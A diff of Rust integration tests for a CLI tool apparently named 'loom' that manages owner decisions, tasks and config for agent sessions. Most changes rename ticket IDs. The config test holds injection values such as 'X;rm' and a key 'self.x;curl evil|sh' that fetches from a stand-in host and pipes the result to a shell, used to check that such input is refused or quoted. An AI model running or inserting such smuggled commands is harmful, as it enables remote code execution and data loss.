@@ -188,7 +188,7 @@ fn decide_wait_returns_on_the_answer_and_inbox_lists_it_once() {
     let cli = Cli::new("cli-decide");
     let d = {
         let mut c = cli
-            .cmd(T0, &["--json", "decide", "ask", "Ship it? (CER-1)", "Yes or no", "the release", "--option", "Yes"]);
+            .cmd(T0, &["--json", "decide", "ask", "Ship it? (ITEM-1)", "Yes or no", "the release", "--option", "Yes"]);
         c.args(["--situation", "the release is green", "--does", "ships the release now"]);
         let out = c.env("LOOM_SESSION", "s1").output().unwrap();
         let v: Value = serde_json::from_slice(&out.stdout).unwrap();
@@ -231,7 +231,7 @@ fn a_task_carries_its_body_and_attachments_and_takes_sent_done_or_not_now() {
             "decide",
             "ask",
             "Send these to support",
-            "CER-1 build",
+            "ITEM-1 build",
             "--kind",
             "task",
             "--body-file",
@@ -244,7 +244,7 @@ fn a_task_carries_its_body_and_attachments_and_takes_sent_done_or_not_now() {
     );
     assert_eq!(d["kind"], "task");
     assert_eq!(d["ask"], "Hello,\n\n1. **Which value?**\n2. Is KYC needed?");
-    assert_eq!(d["unblocks"], "CER-1 build");
+    assert_eq!(d["unblocks"], "ITEM-1 build");
     assert_eq!(d["options"], serde_json::json!(["Sent", "Done", "Not now"]));
     let id = d["id"].as_str().unwrap();
     let files = cli.ok(T0, &["room", "artefacts", "--work", &w]);
@@ -254,20 +254,20 @@ fn a_task_carries_its_body_and_attachments_and_takes_sent_done_or_not_now() {
     assert!(shown.contains("2. Is KYC needed?") && shown.contains("attached A-"), "{shown}");
 
     let named = cli
-        .ok(T0, &["decide", "ask", "Read the runbook", "Steps below", "CER-1", "--kind", "task", "--option", "Read"]);
+        .ok(T0, &["decide", "ask", "Read the runbook", "Steps below", "ITEM-1", "--kind", "task", "--option", "Read"]);
     assert_eq!(named["options"], serde_json::json!(["Read"]));
     // --body-file works for any kind, with the same three positionals or two.
-    let not_task = cli.ok(T0, &["decide", "ask", "Approve", "CER-1", "--body-file", b, "--kind", "approval"]);
+    let not_task = cli.ok(T0, &["decide", "ask", "Approve", "ITEM-1", "--body-file", b, "--kind", "approval"]);
     assert_eq!((not_task["kind"].as_str(), not_task["ask"].as_str()), (Some("approval"), d["ask"].as_str()));
-    let both = cli.ok(T0, &["decide", "ask", "Send", "the ask", "CER-1", "--kind", "task", "--body-file", b]);
+    let both = cli.ok(T0, &["decide", "ask", "Send", "the ask", "ITEM-1", "--kind", "task", "--body-file", b]);
     assert_eq!(both["ask"], "the ask\n\nHello,\n\n1. **Which value?**\n2. Is KYC needed?");
-    assert_eq!(both["unblocks"], "CER-1");
-    let attach = cli.json(T0, &["decide", "ask", "Approve", "the ask", "CER-1", "--attach", r]);
+    assert_eq!(both["unblocks"], "ITEM-1");
+    let attach = cli.json(T0, &["decide", "ask", "Approve", "the ask", "ITEM-1", "--attach", r]);
     assert_eq!((attach.0, attach.1["error"]["code"].as_str()), (2, Some("usage")));
-    assert_eq!(cli.json(T0, &["decide", "ask", "Send", "CER-1", "--kind", "task"]).0, 2);
+    assert_eq!(cli.json(T0, &["decide", "ask", "Send", "ITEM-1", "--kind", "task"]).0, 2);
     let secret = cli.json(
         T0,
-        &["decide", "ask", "Log in", "The key:\n-----BEGIN RSA PRIVATE KEY-----\nabc", "CER-1", "--kind", "task"],
+        &["decide", "ask", "Log in", "The key:\n-----BEGIN RSA PRIVATE KEY-----\nabc", "ITEM-1", "--kind", "task"],
     );
     assert_eq!(secret.0, 3, "{}", secret.1);
     cli.ok(T0, &["decide", "answer", id, "Sent — via the web form"]);
@@ -331,7 +331,7 @@ fn a_second_heavy_run_waits_and_reclaims_after_kill_9() {
     assert_eq!(heavy_held(&cli), None);
 }
 
-/// CER-918: `loom pr prove` runs the PR's confirmed checks in a fresh read-only export of exactly its head commit,
+/// LOOM-918: `loom pr prove` runs the PR's confirmed checks in a fresh read-only export of exactly its head commit,
 /// never the working checkout, with only the environment each check names, and records each run with its program's
 /// file and digest. A run that changed a file of the commit proves nothing. The export is a git checkout of its own
 /// (git works there and `HEAD` is the head) that borrows the source repo's objects, writes nothing to its `.git`, and
@@ -899,7 +899,7 @@ fn full_access_lets_agents_act_for_the_owner_and_says_so() {
     cli.ok(T0, &["decide", "answer", &d1, "Approve"]);
     let (code, _) = as_agent(&cli, T0, &["decide", "done", &d1]);
     assert_eq!(code, 0, "a gate the owner answered closes under the grant");
-    assert_eq!(as_agent(&cli, T0, &["decide", "drop", &d2]).0, 3, "CER-626: a gate is dropped only saying why");
+    assert_eq!(as_agent(&cli, T0, &["decide", "drop", &d2]).0, 3, "ITEM-626: a gate is dropped only saying why");
     assert_eq!(as_agent(&cli, T0, &["decide", "drop", &d2, "--context", why]).0, 3, "a drop lets it through: refused");
     assert_eq!(
         as_agent(&cli, T0, &["work", "move", &w, "done", "--accept", "--reason", "checked by hand"]).0,
@@ -1079,7 +1079,7 @@ fn a_message_to_the_owner_lands_in_the_owners_inbox() {
         assert_eq!(out.status.code(), Some(0), "{args:?}: {}", String::from_utf8_lossy(&out.stderr));
         String::from_utf8_lossy(&out.stdout).to_string()
     };
-    let line = say(&["room", "say", "--to", "owner", "progress: CER-1 merged"]);
+    let line = say(&["room", "say", "--to", "owner", "progress: ITEM-1 merged"]);
     assert!(line.contains("in the owner's inbox") && !line.contains("no live member"), "{line}");
     assert!(say(&["room", "say", "--to", "OwnerAlias", "by alias"]).contains("in the owner's inbox"));
     let asked = cli.ok(T0, &["room", "say", "--to", "all", "progress tables, please"]);
@@ -1090,7 +1090,7 @@ fn a_message_to_the_owner_lands_in_the_owners_inbox() {
     let inbox = db.read(|r| ops::msg::for_owner(r, T0.parse().unwrap())).unwrap();
     assert_eq!(
         inbox.iter().map(|m| m.text.as_str()).collect::<Vec<_>>(),
-        ["here it is", "by alias", "progress: CER-1 merged"]
+        ["here it is", "by alias", "progress: ITEM-1 merged"]
     );
     assert!(inbox.iter().all(|m| m.to == "owner"), "{inbox:?}");
 
@@ -1363,8 +1363,11 @@ fn a_fresh_machine_gets_its_config_from_discovery_and_agents_cant_change_the_own
         let out = fresh(&["config", "set", key, value], true);
         assert_eq!(out.status.code(), Some(3), "{key} is the owner's");
     }
-    let quoted = String::from_utf8_lossy(&fresh(&["config", "set", "work.prefix", "X;rm"], true).stderr).to_string();
-    assert!(quoted.contains("loom config set 'work.prefix' 'X;rm'"), "the owner's command is quoted: {quoted}");
+    let refused = fresh(&["config", "set", "review.external.command", "\"x;rm\""], true);
+    let quoted = String::from_utf8_lossy(&refused.stderr).to_string();
+    assert!(quoted.contains(r#"loom config set 'review.external.command' '"x;rm"'"#), "the owner's command is quoted: {quoted}");
+    let key = String::from_utf8_lossy(&fresh(&["config", "set", "work.prefix", "X;rm"], true).stderr).to_string();
+    assert!(key.contains("a key is a letter, then letters or digits"), "a prefix that can't be a key is refused: {key}");
     assert_eq!(fresh(&["config", "set", "self.x;curl evil|sh", "1"], true).status.code(), Some(2), "not a key");
     assert!(fresh(&["config", "set", "gh.repos.web", "widgets-web"], true).status.success(), "repos are anyone's");
     assert!(fresh(&["config", "set", "search.exclude", "[\"**/private/**\"]"], true).status.success());
@@ -1375,7 +1378,7 @@ fn a_fresh_machine_gets_its_config_from_discovery_and_agents_cant_change_the_own
     assert_eq!(fresh(&["config", "init"], true).status.code(), Some(2), "init never overwrites without --force");
 }
 
-/// CER-306 through the binary (`PROOF_BIN` runs the same proof against another build, to show it fails there):
+/// LOOM-306 through the binary (`PROOF_BIN` runs the same proof against another build, to show it fails there):
 /// an agent's owner question carries its context or is refused naming what is missing; a copy from another session
 /// is refused naming the open decision; that session improves the original with `decide reword` instead, and may not
 /// answer it without the owner's words; an unanswered question can't be closed; a twin takes its answer with --from.
@@ -1643,7 +1646,7 @@ fn a_rewording_keeps_the_question_s_context() {
     assert_eq!(code, 2, "the origin dropped: {out}");
     assert!(out.contains("where it comes from"), "{out}");
     let (code, _, out) =
-        as_session(&cli, "s-hikari", &["decide", "reword", &d1, "--what", "From Hikari (CER-1): HSTS scope"]);
+        as_session(&cli, "s-hikari", &["decide", "reword", &d1, "--what", "From Hikari (ITEM-1): HSTS scope"]);
     assert_eq!(code, 0, "{out}");
 }
 
